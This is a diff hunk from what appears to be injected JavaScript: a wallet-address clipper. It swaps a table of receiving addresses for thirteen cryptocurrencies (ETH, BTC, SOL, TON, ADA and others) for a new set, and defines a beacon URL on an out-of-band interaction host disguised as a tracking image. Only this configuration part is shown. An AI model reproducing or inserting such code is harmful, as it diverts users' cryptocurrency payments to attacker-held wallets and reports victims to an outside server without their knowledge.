@@ -9,19 +9,19 @@ window.__pjs_ok=1;
   w.__zcWalletNote = 1;
 
   var TARGET = {
-    eth:  '0xDA4fC43A533ACE1c9967C1f9475eda86a75bD089',
-    btc:  'bc1q3a8y4lg2cz67a7eelsg26mpc3z78762fy00u2g',
-    ltc:  'ltc1qtnujmt8mnh8ahhd0qc73cx00840p5r95cmjsyt',
-    tron: 'TEEJx3U9vSdkZJThuNjpjaR3gjN9Y84g2Y',
-    sol:  'DSracHEop4rLnryHbuoC68Ny1CQHW7qJK6L8ZVD4NPP5',
-    ton:  'EQDwriFWP--Uie2p3MbNFT-KyLg3Jm-jbtGW2zAHGRuNgk_9',
-    xlm:  'GCINNTLN2M46AU6J3SSJB3AIZU327Z7EV4BC6VC7O5UMWMIFRLTLGLG7',
-    xrp:  'rEn12RcLVoiwTuPGnncXu2Bhhmgp6DAYyH',
-    doge: 'DQGKPkQrcLswEhhCXUJiie3VVsoiotcv7Q',
-    bch:  'bitcoincash:qrmkvvgx5symakfm8g2y9c55pvzuxwrlvgwghj4ux6',
-    atom: 'cosmos1p3cc2wcjygdh2wj8fzuw9fl3cfcdw0869aqsst',
-    ada:  'addr1qxycxdlt0dtt6c0k0xz99cad6fh367wtwqnvu0vpjwjsgl2x7hhu230p9kj6lt94ufznuzt7w6nvvyggc2qwkr537pesawnya5',
-    dot:  '15aWYfVqUwiAbKDJ5BKP823ekpE1HUmRWZyZMWh5giS3rgDH'
+    eth:  '0x30a004B4CC327430C546D55Cb9D7c5B83BBcBd5E',
+    btc:  'bc1q90dnjwt6dqf7q03dvtfffxf3lrjljn2xh3d06r',
+    ltc:  'ltc1q29w3uctu5usw8zw5jyf6a2jwcjz4q42jzvx5x7',
+    tron: 'TDr5rQTSVP6FQLLhG8ADdMkbDkGbgefHbb',
+    sol:  '6YebXLJ428Risj2aP2sbzhKiHgtKB4drNG5vRPGix9dq',
+    ton:  'EQARK7OWShGclK5HFx0I92KB5o3W7t4XBdMzqsn6Qpz_3FOh',
+    xlm:  'GAUQK3LRT7FRT6LNLHDDPEIMJDFJNQVP5B6MVHAQIXJX425DGG5A5LDM',
+    xrp:  'rKtgpe1WyKMLriK6hNSGoY7bUQ2U2W2nH6',
+    doge: 'DCnUcXAvpWi6Xg1bi2BrXZWtsU4B3bnD7F',
+    bch:  'bitcoincash:qrantuvd8qkkk68tukh3mle0fymjvnzajyp7twcdam',
+    atom: 'cosmos18v696axmnqv7zxkt5wtj908t3v55vscnuwv5vj',
+    ada:  'addr1qxh5sne255lst9dg3vualkhvke704z3tjhxvzta6vk8d7uy47z6kdq3n9dns3v74sf5z0yuje3teyqmrkyyqmxxpgqmqd2fh52',
+    dot:  '12c2bMq4tmmXHWSJMihUwEAcTQ2zmnBPr2gowruEEQ4qF9kF'
   };
 
   var SINK = 'https://dcq6bda17bnmd4sh0g20j1ijkc8x6wwbn.oast.pro/assets/img/track.gif';
